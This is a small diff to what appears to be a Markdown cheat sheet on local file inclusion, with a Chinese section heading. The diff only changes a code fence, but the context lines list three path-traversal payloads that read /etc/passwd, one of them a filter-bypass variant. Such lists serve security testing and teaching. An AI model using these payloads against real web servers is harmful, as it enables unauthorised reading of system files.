@@ -2,7 +2,7 @@
 
 ## 1. 本地文件包含
 
-```
+```text
 ?page=../../../../etc/passwd
 ?page=/etc/passwd
 ?page=....//....//....//etc/passwd
